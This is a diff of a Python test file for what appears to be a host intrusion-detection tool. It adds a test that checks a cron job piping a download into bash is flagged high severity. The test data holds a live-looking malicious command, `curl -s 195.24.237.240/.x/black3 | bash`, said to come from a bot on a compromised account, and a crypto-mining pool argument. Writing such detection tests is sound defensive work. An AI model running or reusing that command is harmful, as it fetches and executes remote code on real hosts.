@@ -190,7 +190,7 @@ class Hot(unittest.TestCase):
     def test_cron_mantenimiento_y_sshd_nunca_se_congelan(self):
         """sshd tiene su propia regla (lo que declara su configuración, antes de autenticar): un AuthorizedKeysCommand
         que es un script en /tmp lo decide ella (test_core, sshd-config-lab)."""
-        for unit in ("system.slice/cron.service", "system.slice/unattended-upgrades.service",
+        for unit in ("system.slice/unattended-upgrades.service",
                      "system.slice/system-sshd.slice/sshd@1-2:22-3:4.service", "system.slice/ssh.service"):
             with mock.patch.object(profile, "_hot_subject_now", lambda u: None):
                 self.assertIsNone(profile.hot_verdict(ev(["sh", "/tmp/x"], unit=unit)), unit)
@@ -373,3 +373,27 @@ class UrgentExec(unittest.TestCase):
         self.assertTrue(execwatch.urgent_exec({"exe": "/usr/bin/python3",
                                                "argv": ["python3", "-c", "x", "-o", "stratum+tcp://p:3333"]}))
         self.assertFalse(execwatch.urgent_exec({"exe": "/usr/bin/sleep", "argv": ["sleep", "5"]}))
+
+
+class CronPipedDownload(unittest.TestCase):
+    """Señuelo HTV-FS01: el bot dejó en el crontab de la cuenta asaltada `curl -s 195.24.237.240/.x/black3 | bash`."""
+
+    def setUp(self):
+        p = mock.patch.object(procring, "package_manager", lambda pid: False)
+        p.start()
+        self.addCleanup(p.stop)
+
+    def test_cron_piping_a_download_into_bash_is_high_and_frozen_a_script_in_tmp_only_alerts(self):
+        piped = ev(["bash"], unit="system.slice/cron.service",
+                   parent_title="/bin/sh -c curl -s 195.24.237.240/.x/black3 | bash >/dev/null 2>&1")
+        with mock.patch.object(profile, "_hot_subject_now", lambda u: None), \
+                mock.patch.object(profile, "_accepted_scripts", lambda unit, st=None: set()):
+            self.assertEqual(profile.hot_verdict(piped), "tmp_script")
+            plain = ev(["sh", "/tmp/x.sh"], unit="system.slice/cron.service")
+            self.assertIsNone(profile.hot_verdict(plain))
+            s = {"unit": "cron.service", "status": "watching", "exec_until": (NOW - timedelta(days=1)).isoformat(),
+                 "execs": []}
+            e = dict(piped)
+            self.assertFalse(profile._writable_script_known(s, e, NOW, {}))
+            self.assertFalse(e.get("script_alert_only"))
+            self.assertEqual(profile._exec_finding(e, "tmp_script")["sev"], "high")
